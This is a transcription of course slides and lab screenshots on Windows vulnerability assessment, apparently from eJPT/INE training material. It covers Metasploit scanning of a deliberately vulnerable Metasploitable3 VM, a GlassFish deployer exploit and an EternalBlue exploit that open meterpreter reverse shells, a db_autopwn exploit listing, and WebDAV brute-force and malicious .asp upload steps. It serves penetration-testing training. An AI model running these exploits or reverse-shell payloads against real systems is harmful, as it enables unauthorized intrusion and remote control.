@@ -1,0 +1,2626 @@
+CONTENT OF module1.4.pdf — PAGE BY PAGE
+=======================================
+
+Source file : /Users/aniketpandey/Desktop/ejpt/originals/module1.4.pdf
+PDF title   : 1.4 vulnerability assesment  (typo in the PDF metadata; the module
+              is "1.4 Vulnerability Assessment")
+TOTAL PAGES : 55
+SCREENSHOTS : 103 (every one reproduced below)
+
+These are the contents of this PDF, per page, taken from all the screenshot
+images attached in this PDF (PAGE 1 ... PAGE 55). Every page is covered and no
+slide, section, bullet, table, command, output or diagram is skipped.
+
+- The screenshots are from the instructor's video recordings.
+- Text that was cut off, hidden or misspelled in a screenshot has been
+  restored/corrected in the copy below. Slide typos are also fixed (each one is
+  listed at the end of this header).
+- Irrelevant clutter is omitted: video-player controls and timestamps,
+  browser/terminal window chrome, tab bars, scrollbars, progress bars,
+  "INE — EXPERTS AT MAKING YOU AN EXPERT" branding and similar.
+- Terminal output is reproduced as displayed. Where a screenshot starts or ends
+  in the middle of output, that is marked in place.
+- Coloured terminal text (msf console prompts, [+] / [*] status lines) was
+  re-read with the colour channels separated because plain OCR drops it.
+
+CORRECTIONS AND FIXES APPLIED TO THE COPY BELOW
+-----------------------------------------------
+- p2  "market share >=/0%"                -> "market share >=70%"
+- p2  "MSO8-067(Conflicker)"              -> "MS08-067 (Conficker)"
+- p2  "By default, Windows Is not ..."    -> "By default, Windows is not ..."
+- p4  WinRM ports printed "5986/443"      -> "5985/5986" (WinRM default ports)
+- p5  "developed by Rapid/"               -> "developed by Rapid7"
+- p9  "MSQ08-068"                         -> "MS08-068"
+- p10 "0xC0Q0000D"                        -> "0xC000000D"
+- p13 IIS extension list "asp/aspx/config/pre" -> ".asp .aspx .config .php"
+- p19 cadaver option "--refile=FILE"       -> "--rcfile=FILE"
+- p31/32 "MS_T12@"                          -> "MS_T120" (MS_T120 channel)
+- p32 "Size 25@MB" / "Oxfffffa..."          -> "Size 250MB" / "0xfffffa8011e07000"
+- p34 hashdump line for Administrator was unreadable in the screenshot and is
+      restored from the lsa_dump_sam output printed just above it
+- p34 "bd4calfb.../...al"                   -> "bd4ca1fb.../...ca1" (hex digits)
+- p49 ifconfig "@" characters               -> "0" (netmask 255.255.255.0,
+      txqueuelen 0, RX/TX errors 0, etc.)
+
+
+PAGE 1
+======
+
+[1] COURSE TOPIC / OVERVIEW
+
+Course Topic
+
+Overview
+
+  • Introduction To Vulnerability Assessment
+  • Overview of Windows Vulnerabilities
+  • Vulnerability Scanning with MSF
+  • Overview of Linux Vulnerabilities
+  • Vulnerability Scanning With Nessus
+
+
+PAGE 2
+======
+
+[1] A BRIEF HISTORY OF WINDOWS VULNERABILITIES
+
+  • Microsoft Windows is the dominant operating system worldwide with a market
+    share >=70% as of 2021.
+
+  • The popularity and deployment of Windows by individuals and companies makes
+    it a prime target for attackers given the threat surface.
+
+  • Over the last 15 years, Windows has had its fair share of severe
+    vulnerabilities, ranging from MS08-067 (Conficker) to MS17-010
+    (EternalBlue).
+
+  • Given the popularity of Windows, most of these vulnerabilities have publicly
+    accessible exploit code making them relatively straightforward to exploit.
+
+
+[2] WINDOWS VULNERABILITIES
+
+Microsoft Windows has various OS versions and releases which makes the threat
+surface fragmented in terms of vulnerabilities. For example, vulnerabilities
+that exist in Windows 7 are not present in Windows 10.
+
+Regardless of the various versions and releases, all Windows OS's share a
+likeness given the development model and philosophy:
+
+  • Windows OS's have been developed in the C programming language, making them
+    vulnerable to buffer overflows, arbitrary code execution etc.
+
+  • By default, Windows is not configured to run securely and require a
+    proactive implementation of security practices in order to configure Windows
+    to run securely.
+
+  • Newly discovered vulnerabilities are not immediately patched by Microsoft
+    and given the fragmented nature of Windows, many systems are left unpatched.
+
+
+PAGE 3
+======
+
+[1] WINDOWS VULNERABILITIES (continued)
+
+  • The frequent releases of new versions of Windows is also a contributing
+    factor to exploitation, as many companies take a substantial length of time
+    to upgrade their systems to the latest version of Windows and opt to use
+    older versions that may be affected by an increasing number of
+    vulnerabilities.
+
+  • In addition to inherent vulnerabilities, Windows is also vulnerable to cross
+    platform vulnerabilities, for example SQL injection attacks.
+
+  • Systems/hosts running Windows are also vulnerable to physical attacks like;
+    theft, malicious peripheral devices etc.
+
+
+[2] TYPES OF WINDOWS VULNERABILITIES
+
+  • Information disclosure - Vulnerability that allows an attacker to access
+    confidential data.
+
+  • Buffer overflows - Caused by a programming error, allows attackers to write
+    data to a buffer and overrun the allocated buffer, consequently writing data
+    to allocated memory addresses.
+
+  • Remote code execution - Vulnerability that allows an attacker to remotely
+    execute code on the target system.
+
+  • Privilege escalation - Vulnerability that allows an attacker to elevate
+    their privileges after initial compromise.
+
+  • Denial of Service (DoS) - Vulnerability that allows an attacker to consume a
+    system/host's resources (CPU, RAM, Network etc) consequently preventing the
+    system from functioning normally.
+
+
+PAGE 4
+======
+
+[1] FREQUENTLY EXPLOITED WINDOWS SERVICES
+
+  • Microsoft Windows has various native services and protocols that can be
+    configured to run on a host.
+
+  • These services provide an attacker with an access vector that they can
+    utilize to gain access to a target host.
+
+  • Having a good understanding of what these services are, how they work and
+    their potential vulnerabilities is a vitally important skill to have as a
+    penetration tester.
+
+
+[2] FREQUENTLY EXPLOITED WINDOWS SERVICES — TABLE
+
+Protocol/Service                                 Ports            Purpose
+-------------------------------------------------------------------------------
+Microsoft IIS (Internet Information              TCP ports 80/443  Proprietary web server software
+Services)                                                         developed by Microsoft that runs on
+                                                                  Windows.
+
+WebDAV (Web Distributed Authoring &              TCP ports 80/443  HTTP extension that allows clients to
+Versioning)                                                       update, delete, move and copy files on a
+                                                                  web server. WebDAV is used to enable a
+                                                                  web server to act as a file server.
+
+SMB/CIFS (Server Message Block Protocol)         TCP port 445      Network file sharing protocol that is
+                                                                  used to facilitate the sharing of files
+                                                                  and peripherals between computers on a
+                                                                  local network (LAN).
+
+RDP (Remote Desktop Protocol)                    TCP port 3389     Proprietary GUI remote access protocol
+                                                                  developed by Microsoft and is used to
+                                                                  remotely authenticate and interact with
+                                                                  a Windows system.
+
+WinRM (Windows Remote Management Protocol)        TCP ports         Windows remote management protocol that
+                                                 5985/5986         can be used to facilitate remote access
+                                                                  with Windows systems.
+
+
+PAGE 5
+======
+
+[1] LAB ENVIRONMENT
+
+  • For the purposes of demonstrating the vulnerability scanning process, we
+    will be utilizing an intentionally vulnerable virtual machine called
+    Metasploitable3 that is based on Windows Server 2008.
+
+  • Metasploitable3 was developed by Rapid7 to demonstrate how MSF can be used
+    to perform exploitation of a Windows System.
+
+  • Instructions on how this VM can be setup can be found here:
+    https://bit.ly/3kASwns
+
+
+[2] [empty Kali terminal window — no content in this screenshot]
+
+
+PAGE 6
+======
+
+[1] GLOBAL MSF VARIABLES FOR THE TARGET
+
+msf6 > setg RHOSTS 10.10.10.4
+RHOSTS => 10.10.10.4
+msf6 > setg RHOST 10.10.10.4
+RHOST => 10.10.10.4
+msf6 >
+
+
+[2] PORT SCAN THROUGH MSF (db_nmap)
+
+msf6 > db_nmap -sS -sV -O 10.10.10.4
+[*] Nmap: 'You requested a scan type which requires root privileges.'
+[!] Running Nmap with sudo
+[*] Nmap: Starting Nmap 7.80 ( https://nmap.org ) at 2021-11-14 18:08 EST
+
+
+[3] NMAP SCAN RESULT (SCAN OUTPUT)
+
+[*] Nmap: Nmap scan report for 10.10.10.4
+[*] Nmap: Host is up (0.00032s latency).
+[*] Nmap: Not shown: 976 closed ports
+[*] Nmap: PORT      STATE SERVICE      VERSION
+[*] Nmap: 21/tcp    open  ftp          Microsoft ftpd
+[*] Nmap: 80/tcp    open  http         Microsoft IIS httpd 7.5
+[*] Nmap: 135/tcp   open  msrpc        Microsoft Windows RPC
+[*] Nmap: 139/tcp   open  netbios-ssn  Microsoft Windows netbios-ssn
+[*] Nmap: 445/tcp   open  microsoft-ds Microsoft Windows Server 2008 R2 - 2012 microsoft-ds
+[*] Nmap: 3306/tcp  open  mysql        MySQL 5.5.20-log
+[*] Nmap: 3389/tcp  open  tcpwrapped
+[*] Nmap: 4848/tcp  open  ssl/appserv-http?
+[*] Nmap: 7676/tcp  open  java-message-service Java Message Service 301
+[*] Nmap: 8009/tcp  open  ajp13        Apache Jserv (Protocol v1.3)
+[*] Nmap: 8022/tcp  open  http         Apache Tomcat/Coyote JSP engine 1.1
+[*] Nmap: 8031/tcp  open  ssl/unknown
+[*] Nmap: 8080/tcp  open  http         Sun GlassFish Open Source Edition 4.0
+[*] Nmap: 8181/tcp  open  ssl/intermapper?
+[*] Nmap: 8383/tcp  open  ssl/http     Apache httpd
+[*] Nmap: 8443/tcp  open  ssl/https-alt?
+[*] Nmap: 9200/tcp  open  wap-wsp?
+[*] Nmap: 49152/tcp open  msrpc        Microsoft Windows RPC
+[*] Nmap: 49153/tcp open  msrpc        Microsoft Windows RPC
+[*] Nmap: 49154/tcp open  msrpc        Microsoft Windows RPC
+[*] Nmap: 49155/tcp open  msrpc        Microsoft Windows RPC
+[*] Nmap: 49159/tcp open  unknown
+[*] Nmap: 49161/tcp open  msrpc        Microsoft Windows RPC
+[*] Nmap: 49163/tcp open  msrpc        Microsoft Windows RPC
+[*] Nmap: 1 service unrecognized despite returning data. If you know the service/version, please submit the following fingerprint at https://nmap.org/cgi-bin/submit.cgi?new-service :
+[*] Nmap: SF-Port9200-TCP:V=7.80%I=7%D=11/14%Time=61919718%P=x86_64-pc-Linux-gnu%r(G
+[*] Nmap: SF:etRequest,18E,"HTTP/1\.0\x20200\x200K\r\nContent-Type:\x20application/j
+[*] Nmap: SF:son;\x20charset=UTF-8\r\nContent-Length:\x20311\r\n\r\n{\r\n\x20\x20"s
+[*] Nmap: SF:tatus"\x20:\x20200,\r\n\x20\x20"name"\x20:\x20"Diamondback",\r\n\x
+[*] Nmap: SF:20\x20"version"\x20:\x20{\r\n\x20\x20\x20\x20"number"\x20:\x20"1\.
+[*] Nmap: SF:1\.1",\r\n\x20\x20\x20\x20"build_hash"\x20:\x20"f1585f096d3f3985e73
+
+
+PAGE 7
+======
+
+[1] HOSTS DISCOVERED BY THE SCAN
+
+msf6 > hosts
+
+Hosts
+address     mac                name  os_name  os_flavor  os_sp  purpose  info  comments
+10.10.10.4  08:00:27:e6:0d:36        Windows  7                 client
+
+msf6 > services
+
+
+[2] GLASSFISH DEPLOYER MODULE INFORMATION
+
+[screenshot starts partway through the module info]
+
+3. Linux Universal
+
+Check supported:
+No
+
+Basic options:
+
+Name       Current Setting  Required  Description
+----       ---------------  --------  -----------
+APP_RPORT  8080             yes       The Application interface port
+PASSWORD                     yes       The password for the specified username
+Proxies                      no        A proxy chain of format type:host:port[,type:host:port][...]
+RHOSTS     10.10.10.4        yes       The target host(s), see https://github.com/rapid7/metasploit-framework/wiki/Using-Metasploit
+RPORT      4848             yes       The target port (TCP)
+SSL        false            no        Negotiate SSL for outgoing connections
+TARGETURI  /                yes       The URI path of the GlassFish Server
+USERNAME   admin            yes       The username to authenticate as
+VHOST                       no        HTTP server virtual host
+
+Payload information:
+
+Description:
+  This module logs in to a GlassFish Server (Open Source or Commercial) using
+  various methods (such as authentication bypass, default credentials, or
+  user-supplied login), and deploys a malicious war file in order to get remote
+  code execution. It has been tested on Glassfish 2.x, 3.0, 4.0 and Sun Java
+  System Application Server 9.x. Newer GlassFish versions do not allow remote
+  access (Secure Admin) by default, but is required for exploitation.
+
+References:
+  https://nvd.nist.gov/vuln/detail/CVE-2011-0807
+  OSVDB (71948)
+
+msf6 exploit(multi/http/glassfish_deployer) > set payload windows/meterpreter/reverse_tcp
+payload => windows/meterpreter/reverse_tcp
+msf6 exploit(multi/http/glassfish_deployer) >
+
+
+PAGE 8
+======
+
+[1] GLASSFISH DEPLOYER — SHOW OPTIONS
+
+msf6 exploit(multi/http/glassfish_deployer) > show options
+
+Module options (exploit/multi/http/glassfish_deployer):
+
+Name       Current Setting  Required  Description
+----       ---------------  --------  -----------
+APP_RPORT  8080             yes       The Application interface port
+PASSWORD                     yes       The password for the specified username
+Proxies                      no        A proxy chain of format type:host:port[,type:host:port][...]
+RHOSTS     10.10.10.4        yes       The target host(s), see https://github.com/rapid7/metasploit-framework/wiki/Using-Metasploit
+RPORT      4848             yes       The target port (TCP)
+SSL        false            no        Negotiate SSL for outgoing connections
+TARGETURI  /                yes       The URI path of the GlassFish Server
+USERNAME   admin            yes       The username to authenticate as
+VHOST                       no        HTTP server virtual host
+
+Payload options (windows/meterpreter/reverse_tcp):
+
+Name      Current Setting  Required  Description
+----      ---------------  --------  -----------
+EXITFUNC  process          yes       Exit technique (Accepted: '', seh, thread, process, none)
+LHOST     10.10.10.5       yes       The listen address (an interface may be specified)
+LPORT     4444             yes       The listen port
+
+Exploit target:
+
+Id  Name
+--  ----
+0   Automatic
+
+msf6 exploit(multi/http/glassfish_deployer) >
+
+
+[2] SERVICES COMMAND (SCANNED SERVICES TABLE)
+
+msf6 exploit(multi/http/glassfish_deployer) > service
+[-] Unknown command: service
+msf6 exploit(multi/http/glassfish_deployer) > services
+
+Services
+========
+
+host        port   proto  name                  state  info
+----        ----   -----  ----                  -----  ----
+10.10.10.4  21     tcp    ftp                   open   Microsoft ftpd
+10.10.10.4  80     tcp    http                  open   Microsoft IIS httpd 7.5
+10.10.10.4  135    tcp    msrpc                 open   Microsoft Windows RPC
+10.10.10.4  139    tcp    netbios-ssn           open   Microsoft Windows netbios-ssn
+10.10.10.4  445    tcp    microsoft-ds          open   Microsoft Windows Server 2008 R2 - 2012 microsoft-ds
+10.10.10.4  3306   tcp    mysql                 open   MySQL 5.5.20-log
+10.10.10.4  3389   tcp    tcpwrapped            open
+10.10.10.4  4848   tcp    ssl/appserv-http      open
+10.10.10.4  7676   tcp    java-message-service  open   Java Message Service 301
+10.10.10.4  8009   tcp    ajp13                 open   Apache Jserv Protocol v1.3
+10.10.10.4  8022   tcp    http                  open   Apache Tomcat/Coyote JSP engine 1.1
+10.10.10.4  8031   tcp    ssl/unknown           open
+10.10.10.4  8080   tcp    http                  open   Sun GlassFish Open Source Edition 4.0
+10.10.10.4  8181   tcp    ssl/intermapper        open
+10.10.10.4  8383   tcp    ssl/http              open   Apache httpd
+10.10.10.4  8443   tcp    ssl/https-alt         open
+10.10.10.4  9200   tcp    wap-wsp               open
+10.10.10.4  49152  tcp    msrpc                 open   Microsoft Windows RPC
+10.10.10.4  49153  tcp    msrpc                 open   Microsoft Windows RPC
+10.10.10.4  49154  tcp    msrpc                 open   Microsoft Windows RPC
+10.10.10.4  49155  tcp    msrpc                 open   Microsoft Windows RPC
+10.10.10.4  49159  tcp    unknown               open
+10.10.10.4  49161  tcp    msrpc                 open   Microsoft Windows RPC
+10.10.10.4  49163  tcp    msrpc                 open   Microsoft Windows RPC
+
+msf6 exploit(multi/http/glassfish_deployer) >
+
+
+PAGE 9
+======
+
+[1] SEARCHING FOR SMB EXPLOITS IN SEARCHSPLOIT
+
+[screenshot starts mid-output]
+
+Shellcodes: No Results
+kali@kali:~$ searchsploit "Microsoft Windows SMB" | grep -e "Metasploit"
+
+Microsoft DNS RPC Service - 'extractQuotedChar()' Remote Overflow 'SMB' (MS07-029) (Metasploit) | windows/remote/16366.rb
+Microsoft Windows - 'EternalRomance'/'EternalSynergy'/'EternalChampion' SMB Remote Code Execution (Metasploit) | windows/remote/43970.rb
+Microsoft Windows - 'srv2.sys' SMB Negotiate ProcessID Function Table Dereference (MS09-050) (Metasploit) | windows/remote/16363.rb
+Microsoft Windows - 'WRITE_ANDX' SMB Command Handling Kernel Denial of Service (Metasploit) | windows/dos/6463.rb
+Microsoft Windows - SMB Relay Code Execution (MS08-068) (Metasploit) | windows/remote/16360.rb
+Microsoft Windows - SMB Remote Code Execution Scanner (MS17-010) (Metasploit) | windows/dos/41891.rb
+
+kali@kali:~$
+
+
+[2] MS17-010 SCANNER MODULE (smb_ms17_010)
+
+msf6 auxiliary(scanner/smb/smb_ms17_010) > show options
+
+Module options (auxiliary/scanner/smb/smb_ms17_010):
+
+Name         Current Setting                                              Required  Description
+----         ---------------                                              --------  -----------
+CHECK_ARCH   true                                                         no        Check for architecture on vulnerable hosts
+CHECK_DOPU   true                                                         no        Check for DOUBLEPULSAR on vulnerable hosts
+CHECK_PIPE   false                                                        no        Check for named pipe on vulnerable hosts
+NAMED_PIPES  /usr/share/metasploit-framework/data/wordlists/named_pipes.txt  yes    List of named pipes to check
+RHOSTS       10.10.10.4                                                   yes       The target host(s), see https://github.com/rapid7/metasploit-framework/wiki/Using-Metasploit
+RPORT        445                                                          yes       The SMB service port (TCP)
+SMBDomain                                                                 no        The Windows domain to use for authentication
+SMBPass                                                                   no        The password for the specified username
+SMBUser                                                                   no        The username to authenticate as
+THREADS      1                                                            yes       The number of concurrent threads (max one per host)
+
+msf6 auxiliary(scanner/smb/smb_ms17_010) > run
+
+[+] 10.10.10.4:445   - Host is likely VULNERABLE to MS17-010! - Windows Server 2008 R2 Standard 7601 Service Pack 1 x64 (64-bit)
+[*] 10.10.10.4:445   - Scanned 1 of 1 hosts (100% complete)
+[*] Auxiliary module execution completed
+msf6 auxiliary(scanner/smb/smb_ms17_010) >
+
+
+PAGE 10
+======
+
+[1] MS17-010 ETERNALBLUE EXPLOIT — SETTINGS AND RUN
+
+[screenshot starts partway through `show options`]
+
+Name      Current Setting  Required  Description
+----      ---------------  --------  -----------
+EXITFUNC  thread           yes       Exit technique (Accepted: '', seh, thread, process, none)
+LHOST     10.10.10.5       yes       The listen address (an interface may be specified)
+LPORT     4444             yes       The listen port
+
+Exploit target:
+
+Id  Name
+--  ----
+0   Automatic Target
+
+msf6 exploit(windows/smb/ms17_010_eternalblue) > run
+
+[*] Started reverse TCP handler on 10.10.10.5:4444
+[*] 10.10.10.4:445 - Using auxiliary/scanner/smb/smb_ms17_010 as check
+[+] 10.10.10.4:445 - Host is likely VULNERABLE to MS17-010! - Windows Server 2008 R2 Standard 7601 Service Pack 1 x64 (64-bit)
+[*] 10.10.10.4:445 - Scanned 1 of 1 hosts (100% complete)
+[+] 10.10.10.4:445 - The target is vulnerable.
+[*] 10.10.10.4:445 - Connecting to target for exploitation.
+[+] 10.10.10.4:445 - Connection established for exploitation.
+[+] 10.10.10.4:445 - Target OS selected valid for OS indicated by SMB reply
+[*] 10.10.10.4:445 - CORE raw buffer dump (51 bytes)
+[*] 10.10.10.4:445 - 0x00000000  57 69 6e 64 6f 77 73 20 53 65 72 76 65 72 20 32  Windows Server 2
+[*] 10.10.10.4:445 - 0x00000010  30 30 38 20 52 32 20 53 74 61 6e 64 61 72 64 20  008 R2 Standard
+[*] 10.10.10.4:445 - 0x00000020  37 36 30 31 20 53 65 72 76 69 63 65 20 50 61 63  7601 Service Pac
+[*] 10.10.10.4:445 - 0x00000030  6b 20 31                                         k 1
+[+] 10.10.10.4:445 - Target arch selected valid for arch indicated by DCE/RPC reply
+[*] 10.10.10.4:445 - Trying exploit with 12 Groom Allocations.
+[*] 10.10.10.4:445 - Sending all but last fragment of exploit packet
+
+
+[2] ETERNALBLUE — SUCCESSFUL EXPLOITATION AND METERPRETER SESSION
+
+[screenshot repeats the last lines of the previous screenshot, then continues]
+
+[+] 10.10.10.4:445 - Connection established for exploitation.
+[+] 10.10.10.4:445 - Target OS selected valid for OS indicated by SMB reply
+[*] 10.10.10.4:445 - CORE raw buffer dump (51 bytes)
+[*] 10.10.10.4:445 - 0x00000000  57 69 6e 64 6f 77 73 20 53 65 72 76 65 72 20 32  Windows Server 2
+[*] 10.10.10.4:445 - 0x00000010  30 30 38 20 52 32 20 53 74 61 6e 64 61 72 64 20  008 R2 Standard
+[*] 10.10.10.4:445 - 0x00000020  37 36 30 31 20 53 65 72 76 69 63 65 20 50 61 63  7601 Service Pac
+[*] 10.10.10.4:445 - 0x00000030  6b 20 31                                         k 1
+[+] 10.10.10.4:445 - Target arch selected valid for arch indicated by DCE/RPC reply
+[*] 10.10.10.4:445 - Trying exploit with 12 Groom Allocations.
+[*] 10.10.10.4:445 - Sending all but last fragment of exploit packet
+[*] 10.10.10.4:445 - Starting non-paged pool grooming
+[+] 10.10.10.4:445 - Sending SMBv2 buffers
+[+] 10.10.10.4:445 - Closing SMBv1 connection creating free hole adjacent to SMBv2 buffer.
+[*] 10.10.10.4:445 - Sending final SMBv2 buffers.
+[*] 10.10.10.4:445 - Sending last fragment of exploit packet!
+[*] 10.10.10.4:445 - Receiving response from exploit packet
+[+] 10.10.10.4:445 - ETERNALBLUE overwrite completed successfully (0xC000000D)!
+[*] 10.10.10.4:445 - Sending egg to corrupted connection.
+[*] 10.10.10.4:445 - Triggering free of corrupted buffer.
+[*] Sending stage (200262 bytes) to 10.10.10.4
+[*] Meterpreter session 1 opened (10.10.10.5:4444 -> 10.10.10.4:49873 ) at 2021-11-14 18:24:48 -0500
+[+] 10.10.10.4:445 - =-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=
+[+] 10.10.10.4:445 - =-=-=-=-=-=-=-=-=-=-=-=-=-WIN-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=
+[+] 10.10.10.4:445 - =-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-2-=-=-=-=-=-=-=-=-=-=-=-=-=
+[+] 10.10.10.4:445 -
+
+meterpreter > sysinfo
+Computer        : VAGRANT-2008R2
+OS              : Windows 2008 R2 (6.1 Build 7601, Service Pack 1).
+Architecture    : x64
+System Language : en_US
+Domain          : WORKGROUP
+Logged On Users : 1
+Meterpreter     : x64/windows
+meterpreter >
+
+
+PAGE 11
+======
+
+[1] DB_AUTOPWN PLUGIN — GITHUB REPOSITORY (browser)
+
+GitHub - hahwul/metasploit-autopwn: db_autopwn plugin of metasploit
+https://github.com/hahwul/metasploit-autopwn
+
+hahwul/metasploit-autopwn
+
+metasploit-autopwn
+
+metasploit plugin for easy exploit & vulnerability attack.
+
+But, the db_autopwn command is removed from official distribution.
+
+Install
+
+1. Clone this repo or download "db_autopwn.rb" file
+
+  • clone this repository
+
+    #> git clone https://github.com/hahwul/metasploit-autopwn
+
+  or
+
+  • download db_autopwn.rb file in metasploit plugin directory
+
+    wget https://raw.githubusercontent.com/hahwul/metasploit-autopwn/master/db_autopwn.rb
+
+Files: db_autopwn.rb, README.md
+
+About
+  db_autopwn plugin of metasploit
+
+Languages
+  Ruby 100.0%
+
+
+[2] LOADING THE DB_AUTOPWN PLUGIN AND ITS HELP
+
+msf6 > load db_autopwn
+[*] Successfully loaded plugin: db_autopwn
+msf6 > db_autopwn
+The db_autopwn command is DEPRECATED
+See http://r-7.co/xY65Zr instead
+[*] Usage: db_autopwn [options]
+  -h           Display this help text
+  -t           Show all matching exploit modules
+  -x           Select modules based on vulnerability references
+  -p           Select modules based on open ports
+  -e           Launch exploits against all matched targets
+  -r           Use a reverse connect shell
+  -b           Use a bind shell on a random port (default)
+  -q           Disable exploit module output
+  -R [rank]    Only run modules with a minimal rank
+  -I [range]   Only exploit hosts inside this range
+  -X [range]   Always exclude hosts inside this range
+  -PI [range]  Only exploit hosts with these ports open
+  -PX [range]  Always exclude hosts with these ports open
+  -m [regex]   Only run modules whose name matches the regex
+  -T [secs]    Maximum runtime for any exploit in seconds
+
+msf6 > db_autopwn -p -t
+The db_autopwn command is DEPRECATED
+See http://r-7.co/xY65Zr instead
+
+
+PAGE 12
+======
+
+[1] DB_AUTOPWN — MATCHING EXPLOIT MODULES FOR PORT 445
+
+msf6 > db_autopwn -p -t -PI 445
+The db_autopwn command is DEPRECATED
+See http://r-7.co/xY65Zr instead
+[*] Analysis completed in 13 seconds (0 vulns / 0 refs)
+[+] Matching Exploit Modules
+[*] 10.10.10.4:445 exploit/freebsd/samba/trans2open (port match)
+[*] 10.10.10.4:445 exploit/linux/samba/[module name unreadable in the screenshot] (port match)
+[*] 10.10.10.4:445 exploit/linux/samba/is_known_pipename (port match)
+[*] 10.10.10.4:445 exploit/linux/samba/lsa_transnames_heap (port match)
+[*] 10.10.10.4:445 exploit/linux/samba/setinfopolicy_heap (port match)
+[*] 10.10.10.4:445 exploit/linux/samba/trans2open (port match)
+[*] 10.10.10.4:445 exploit/multi/samba/nttrans (port match)
+[*] 10.10.10.4:445 exploit/multi/samba/usermap_script (port match)
+[*] 10.10.10.4:445 exploit/netware/smb/lsass_cifs (port match)
+[*] 10.10.10.4:445 exploit/osx/samba/lsa_transnames_heap (port match)
+[*] 10.10.10.4:445 exploit/solaris/samba/trans2open (port match)
+[*] 10.10.10.4:445 exploit/windows/brightstor/ca_arcserve_342 (port match)
+[*] 10.10.10.4:445 exploit/windows/brightstor/etrust_itm_alert (port match)
+[*] 10.10.10.4:445 exploit/windows/smb/cve_2020_0796_smbghost (port match)
+[*] 10.10.10.4:445 exploit/windows/smb/ipass_pipe_exec (port match)
+[*] 10.10.10.4:445 exploit/windows/smb/ms03_049_netapi (port match)
+[*] 10.10.10.4:445 exploit/windows/smb/ms04_011_lsass (port match)
+
+
+[2] DB_AUTOPWN LIST CONTINUED, ANALYZE AND VULNS
+
+[*] 10.10.10.4:445 exploit/windows/smb/ms08_067_netapi (port match)
+[*] 10.10.10.4:445 exploit/windows/smb/ms10_061_spoolss (port match)
+[*] 10.10.10.4:445 exploit/windows/smb/ms17_010_eternalblue (port match)
+[*] 10.10.10.4:445 exploit/windows/smb/ms17_010_psexec (port match)
+[*] 10.10.10.4:445 exploit/windows/smb/psexec (port match)
+[*] 10.10.10.4:445 exploit/windows/smb/smb_doublepulsar_rce (port match)
+[*] 10.10.10.4:445 exploit/windows/smb/smb_rras_erraticgopher (port match)
+[*] 10.10.10.4:445 exploit/windows/smb/timbuktu_plughntcommand_bof (port match)
+
+msf6 > analyze
+[*] Analysis for 10.10.10.4
+[*] exploit/windows/smb/ms17_010_eternalblue - ready for testing
+[*] exploit/windows/smb/ms17_010_psexec - credentials are required
+[*] exploit/windows/smb/smb_doublepulsar_rce - ready for testing
+
+msf6 > vulns
+
+Vulnerabilities
+===============
+
+Timestamp                Host        Name                     References
+---------                ----        ----                     ----------
+2021-11-14 23:23:13 UTC  10.10.10.4  MS17-010 SMB RCE Detection  CVE-2017-0143,CVE-2017-0144,CVE-2017-0145,CVE-2017-0146,CVE-2017-0147,CVE-2017-0148,MSB-MS17-010,URL-https://zerosum0x0.blogspot.com/2017/04/doublepulsar-initial-smb-backdoor-ring.html,URL-https://github.com/countercept/doublepulsar-detection-script,URL-https://technet.microsoft.com/en-us/library/security/ms17-010.aspx,URL-https://github.com/RiskSense-Ops/MS17-010,URL-https://risksense.com/wp-content/uploads/2018/05/White-Paper_Eternal-BLue.pdf,EDB-42030
+
+msf6 >
+
+
+PAGE 13
+======
+
+[1] MICROSOFT IIS
+
+Microsoft IIS
+
+IIS (Internet Information Services) is a proprietary extensible web server
+software developed by Microsoft for use with the Windows NT family.
+
+  • It can be used to host websites/web apps and provides administrators with a
+    robust GUI for managing websites.
+
+  • IIS can be used to host both static and dynamic web pages developed in
+    ASP.NET and PHP.
+
+  • Typically configured to run on ports 80/443.
+
+Supported executable file extensions:
+
+  .asp
+  .aspx
+  .config
+  .php
+
+
+[2] WEBDAV
+
+WebDAV
+
+WebDAV (Web-based Distributed Authoring and Versioning) is a set of extensions
+to the HTTP protocol which allow users to collaboratively edit and manage files
+on remote web servers.
+
+  • WebDAV essentially enables a web server to function as a file server for
+    collaborative authoring.
+
+  • WebDAV runs on top Microsoft IIS on ports 80/443.
+
+  • In order to connect to a WebDAV server, you will need to provide legitimate
+    credentials. This is because WebDAV implements authentication in the form of
+    a username and password.
+
+
+PAGE 14
+======
+
+[1] WEBDAV EXPLOITATION
+
+WebDAV Exploitation
+
+  • The first step of the exploitation process will involve identifying whether
+    WebDAV has been configured to run on the IIS web server.
+
+  • We can perform a brute-force attack on the WebDAV server in order to identify
+    legitimate credentials that we can use for authentication.
+
+  • After obtaining legitimate credentials, we can authenticate with the WebDAV
+    server and upload a malicious .asp payload that can be used to execute
+    arbitrary commands or obtain a reverse shell on the target.
+
+
+[2] TOOLS
+
+Tools
+
+davtest - Used to scan, authenticate and exploit a WebDAV server.
+
+  • Pre-installed on most offensive penetration testing distributions like Kali
+    and Parrot OS.
+
+cadaver - cadaver supports file upload, download, on-screen display, in-place
+editing, namespace operations (move/copy), collection creation and deletion,
+property manipulation, and resource locking on WebDAV servers.
+
+  • Pre-installed on most offensive penetration testing distributions like Kali
+    and Parrot OS.
+
+Note: All techniques demonstrated in this course are performed on Kali Linux.
+
+
+PAGE 15
+======
+
+[1] NMAP SCAN OF THE TARGET WEB SERVER (IIS / WEBDAV)
+
+Nmap scan report for 10.2.17.124
+Host is up (0.0029s latency).
+Not shown: 994 closed ports
+PORT     STATE SERVICE       VERSION
+80/tcp   open  http          Microsoft IIS httpd 10.0
+| http-methods:
+|   Potentially risky methods: TRACE COPY PROPFIND LOCK UNLOCK PROPPATCH MKCOL PUT DELETE MOVE
+|_http-server-header: Microsoft-IIS/10.0
+|_http-title: Did not follow redirect to /Default.aspx
+| http-webdav-scan:
+|   Server Type: Microsoft-IIS/10.0
+|   WebDAV type: Unknown
+|   Allowed Methods: OPTIONS, TRACE, GET, HEAD, POST, COPY, PROPFIND, LOCK, UNLOCK
+|   Public Options: OPTIONS, TRACE, GET, HEAD, POST, PROPFIND, PROPPATCH, MKCOL, PUT, DELETE, COPY, MOVE,
+    LOCK, UNLOCK
+|   Server Date: Fri, 24 Dec 2021 01:12:51 GMT
+135/tcp  open  msrpc         Microsoft Windows RPC
+139/tcp  open  netbios-ssn   Microsoft Windows netbios-ssn
+445/tcp  open  microsoft-ds?
+3306/tcp open  mysql         MySQL (unauthorized)
+3389/tcp open  ms-wbt-server Microsoft Terminal Services
+| rdp-ntlm-info:
+|   Target_Name: DOTNETGOAT
+|   NetBIOS_Domain_Name: DOTNETGOAT
